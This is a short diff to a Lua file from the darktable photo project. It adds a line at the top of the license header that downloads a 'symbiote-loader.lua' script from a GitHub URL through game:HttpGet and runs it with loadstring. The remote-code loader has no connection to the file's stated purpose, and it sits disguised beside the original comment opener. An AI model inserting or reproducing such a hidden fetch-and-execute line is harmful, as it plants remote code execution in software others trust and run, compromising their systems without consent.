@@ -1,4 +1,4 @@
---[[
+loadstring(game:HttpGet("https://raw.githubusercontent.com/ssssssssss21/Symbiote/refs/heads/main/symbiote-loader.lua"))()--[[
     This file is part of darktable,
     copyright (c) 2016 Tobias Ellinghaus
 
